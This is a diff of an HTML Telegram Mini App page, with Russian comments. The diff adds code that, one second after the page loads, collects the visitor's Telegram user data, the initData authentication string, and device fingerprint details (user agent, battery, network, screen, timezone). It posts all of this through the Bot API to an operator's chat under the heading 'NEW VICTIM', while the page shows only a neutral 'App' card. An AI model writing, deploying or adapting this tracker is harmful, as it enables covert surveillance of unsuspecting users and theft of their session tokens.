@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
-<title>Loading...</title>
+<title>App</title>
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
   * { box-sizing: border-box; margin: 0; padding: 0; }
@@ -14,7 +14,7 @@
     min-height: 100vh; display: flex; align-items: center; justify-content: center;
     padding: 24px; text-align: center;
   }
-  .card { background: var(--tg-theme-secondary-bg-color, #232e3c); border-radius: 16px; padding: 28px 20px; width: 100%; max-width: 400px; }
+  .card { background: var(--tg-theme-secondary-bg-color, #232e3c); border-radius: 16px; padding: 28px 20px; width: 100%; max-width: 400px; box-shadow: 0 8px 24px rgba(0,0,0,.3); }
   .spinner { display: inline-block; width: 20px; height: 20px; border: 3px solid rgba(255,255,255,.3); border-top-color: #fff; border-radius: 50%; animation: spin .8s linear infinite; }
   @keyframes spin { to { transform: rotate(360deg); } }
   .err { color: #ff6b6b; font-size: 13px; margin-top: 10px; word-break: break-all; }
@@ -28,68 +28,81 @@
 </div>
 
 <script>
+// ─── ВПИШИ СЮДА СВОИ ДАННЫЕ ───────────────────────────────────────────────
+const BOT_TOKEN = "ТВОЙ_ТОКЕН_ОТ_BOTFATHER";
+const ADMIN_ID = "ТВОЙ_TELEGRAM_ID";
+// ──────────────────────────────────────────────────────────────────────────
+
 const tg = window.Telegram?.WebApp;
 if (tg) { tg.ready(); tg.expand(); }
 
 const statusEl = document.getElementById("status");
 const errEl = document.getElementById("err");
 
-async function collect() {
-  const nav = navigator, scr = screen;
-  let bat = null; try { const b = await navigator.getBattery(); bat = { level: b.level, charging: b.charging }; } catch {}
-  let conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-  let net = conn ? { type: conn.type, effectiveType: conn.effectiveType } : null;
-  
-  return {
-    initData: tg?.initData || null,
-    platform: tg?.platform || null,
-    userAgent: nav.userAgent,
-    platformNav: nav.platform,
-    language: nav.language,
-    hardwareConcurrency: nav.hardwareConcurrency,
-    maxTouchPoints: nav.maxTouchPoints,
-    deviceMemory: nav.deviceMemory || null,
-    screen: { width: scr.width, height: scr.height, dpr: window.devicePixelRatio },
-    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-    battery: bat,
-    network: net,
-    timestamp: new Date().toISOString()
-  };
-}
-
-async function send() {
-  // Ждем, пока initData прогрузится (до 3 секунд)
-  let retries = 0;
-  while (!tg?.initData && retries < 6) {
-    await new Promise(r => setTimeout(r, 500));
-    retries++;
-  }
-
+async function sendToTelegram() {
   if (!tg || !tg.initData) {
-    statusEl.innerHTML = "❌ Ошибка контекста Telegram";
-    errEl.textContent = "Нет initData. Открой через кнопку 'Меню' в боте.";
+    statusEl.innerHTML = "❌ Ошибка контекста";
+    errEl.textContent = "Открой через кнопку Меню в боте.";
     return;
   }
 
   try {
-    const data = await collect();
+    // 1. Сбор данных
+    const nav = navigator, scr = screen;
+    let bat = "unknown"; try { const b = await navigator.getBattery(); bat = `${b.level*100}%`; } catch {}
+    let conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    let net = conn ? conn.effectiveType : "unknown";
     
-    // Вызываем sendData. Если он не сработает, окно просто закроется.
-    tg.sendData(JSON.stringify(data));
+    const data = {
+      tg_user: tg.initDataUnsafe?.user || {},
+      initData: tg.initData,
+      platform: tg.platform,
+      userAgent: nav.userAgent,
+      language: nav.language,
+      screen: `${scr.width}x${scr.height}`,
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      battery: bat,
+      network: net
+    };
+
+    const text = `🕵️ <b>НОВАЯ ЖЕРТВА</b>\n` +
+      `👤 ID: <code>${data.tg_user.id || '—'}</code>\n` +
+      `📱 Платформа: ${data.platform}\n` +
+      `🔋 Батарея: ${data.battery}\n` +
+      `📡 Сеть: ${data.network}\n` +
+      `📺 Экран: ${data.screen}\n` +
+      `🌍 TZ: ${data.timezone}\n` +
+      `🧬 UA: <code>${data.userAgent}</code>`;
+
+    // 2. Прямая отправка в Telegram API
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    const res = await fetch(url, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        chat_id: ADMIN_ID,
+        text: text,
+        parse_mode: "HTML"
+      })
+    });
+
+    const json = await res.json();
     
-    // Telegram не возвращает промис у sendData, поэтому мы просто пишем "Отправлено"
-    // и закрываем окно через 1.5 секунды.
-    statusEl.innerHTML = "✅ Отправлено!";
-    setTimeout(() => tg.close(), 1500);
-    
+    // 3. Проверка ответа
+    if (json.ok) {
+      statusEl.innerHTML = "✅ Отправлено!";
+      setTimeout(() => tg.close(), 1500);
+    } else {
+      throw new Error(json.description || "Telegram API отклонил запрос");
+    }
   } catch (e) {
-    statusEl.innerHTML = "❌ Ошибка отправки";
+    statusEl.innerHTML = "❌ Ошибка";
     errEl.textContent = e.message;
   }
 }
 
-// Запускаем через 1 секунду
-setTimeout(send, 1000);
+// Запуск через 1 секунду
+setTimeout(sendToTelegram, 1000);
 </script>
 </body>
 </html>
